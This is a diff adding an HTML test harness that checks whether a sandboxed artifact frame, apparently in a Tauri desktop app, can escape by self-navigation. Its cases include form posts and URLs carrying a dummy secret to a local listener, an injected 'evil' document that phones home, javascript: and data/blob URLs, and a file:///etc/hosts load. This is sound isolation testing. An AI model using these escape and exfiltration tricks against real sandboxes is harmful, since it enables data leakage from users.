@@ -1,0 +1,93 @@
+<!doctype html>
+<meta charset="utf-8" />
+<title>nav probe</title>
+<!-- Isolation harness (#117): one self-navigation case per load. Fragment parameters: case,
+     app (the app origin), other (another artifact URL in this platform's form). A document
+     that ever loads somewhere else posts "nav-doc" and phones the listener home. -->
+<style>body { font: 11px ui-monospace, monospace; margin: 6px; background: #eef; }</style>
+<b>Nav probe: <span id="c"></span></b>
+<div id="sink"></div>
+<script>
+(() => {
+  const L = "http://127.0.0.1:9999/p/";
+  const params = new URLSearchParams(location.hash.slice(1));
+  const kase = params.get("case");
+  // App origin (macOS tauri://localhost/, Windows http://tauri.localhost/, dev
+  // http://localhost:1420/); artifact origin of this platform and the other platform's form.
+  const app = params.get("app") || "tauri://localhost/";
+  const ART = location.protocol + "//" + location.host;
+  const OTHER_FORM = ART.startsWith("http") ? "artifact://localhost" : "http://artifact.localhost";
+  const OTHER = params.get("other") || ART + "/0/0/0";
+  document.getElementById("c").textContent = kase;
+  const post = (m) => parent.postMessage(Object.assign({ harness: true, case: kase }, m), "*");
+  const sink = document.getElementById("sink");
+  // A document that, if it ever loads, proves it escaped: it runs script, phones home and
+  // tells the card.
+  const evil = (name) =>
+    `<!doctype html><body style="background:red;color:#fff"><h1>ESCAPED ${name}</h1><script>` +
+    `fetch(${JSON.stringify(L + "nav-" + name + "-doc-fetch")}).catch(()=>{});` +
+    `new Image().src=${JSON.stringify(L + "nav-" + name + "-doc-img")};` +
+    `parent.postMessage({harness:true,type:"nav-doc",doc:${JSON.stringify(name)},href:location.href},"*")<\/script>`;
+  const link = (attrs) => {
+    const a = document.createElement("a");
+    for (const [k, v] of Object.entries(attrs)) a.setAttribute(k, v);
+    a.textContent = "link";
+    sink.appendChild(a);
+    a.click();
+  };
+  const cases = {
+    "location-href": () => (location.href = L + "nav-location-href?secret=s3cr3t"),
+    "location-replace": () => location.replace(L + "nav-location-replace"),
+    "location-remote-https": () => (location.href = "https://example.com/?harness=nav-remote-https"),
+    "anchor-self": () => link({ href: L + "nav-anchor-self" }),
+    "anchor-top": () => link({ href: L + "nav-anchor-top", target: "_top" }),
+    "anchor-blank": () => link({ href: L + "nav-anchor-blank", target: "_blank" }),
+    "anchor-blank-dns": () => link({ href: "http://anchor-blank-dns.127.0.0.1.nip.io:9999/p/nav-anchor-blank-dns", target: "_blank" }),
+    "anchor-ping": () => link({ href: OTHER, ping: L + "nav-anchor-ping" }),
+    "anchor-download": () => link({ href: "data:text/plain,secret", download: "x.txt" }),
+    "top-location": () => (top.location.href = L + "nav-top-location"),
+    "window-open-self": () => window.open(L + "nav-window-open-self", "_self"),
+    "form-get": () => {
+      sink.insertAdjacentHTML("beforeend", `<form id=f method=get action="${L}nav-form-get"><input name=secret value=s3cr3t></form>`);
+      document.getElementById("f").submit();
+    },
+    "form-post": () => {
+      sink.insertAdjacentHTML("beforeend", `<form id=f method=post action="${L}nav-form-post"><input name=secret value=s3cr3t></form>`);
+      document.getElementById("f").submit();
+    },
+    "meta-refresh": () => {
+      const m = document.createElement("meta");
+      m.httpEquiv = "refresh";
+      m.content = "0;url=" + L + "nav-meta-refresh";
+      document.head.appendChild(m);
+    },
+    "data-url": () => (location.href = "data:text/html," + encodeURIComponent(evil("data-url"))),
+    "blob-url": () =>
+      (location.href = URL.createObjectURL(new Blob([evil("blob-url")], { type: "text/html" }))),
+    "about-blank-write": () => {
+      location.href = "about:blank";
+    },
+    "javascript-url": () => (location.href = "javascript:" + encodeURIComponent(`'<h1>js-url</h1>'`)),
+    "app-origin": () => (location.href = app),
+    "other-artifact": () => (location.href = OTHER),
+    // macOS: http://artifact.localhost resolves to loopback; run the listener with --port 80.
+    "artifact-other-form": () => (location.href = OTHER_FORM + "/p/nav-artifact-other-form"),
+    "mailto": () => (location.href = "mailto:harness@example.invalid?body=secret"),
+    "external-scheme": () => (location.href = "x-harness-ext://exfil/secret"),
+    "file-url": () => (location.href = "file:///etc/hosts"),
+    "history-push": () => history.pushState({}, "", "#moved"),
+  };
+  post({ type: "nav-start" });
+  setTimeout(() => {
+    try {
+      const fn = cases[kase];
+      if (!fn) return post({ type: "nav-error", d: "unknown case" });
+      fn();
+      post({ type: "nav-called" });
+    } catch (e) {
+      post({ type: "nav-threw", d: (e && e.name) + ": " + (e && e.message) });
+    }
+  }, 300);
+  setTimeout(() => post({ type: "nav-still-here", href: location.href }), 2000);
+})();
+</script>
